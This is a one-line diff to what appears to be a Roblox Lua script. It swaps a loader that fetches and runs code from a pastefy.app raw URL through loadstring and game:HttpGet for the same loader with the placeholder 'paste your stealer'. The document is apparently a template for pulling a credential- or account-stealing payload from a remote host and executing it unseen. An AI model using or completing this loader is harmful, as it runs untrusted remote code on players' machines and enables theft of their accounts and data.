@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://pastefy.app/WSZ7WQzb/raw", true))()
+loadstring(game:HttpGet("paste your stealer"))()
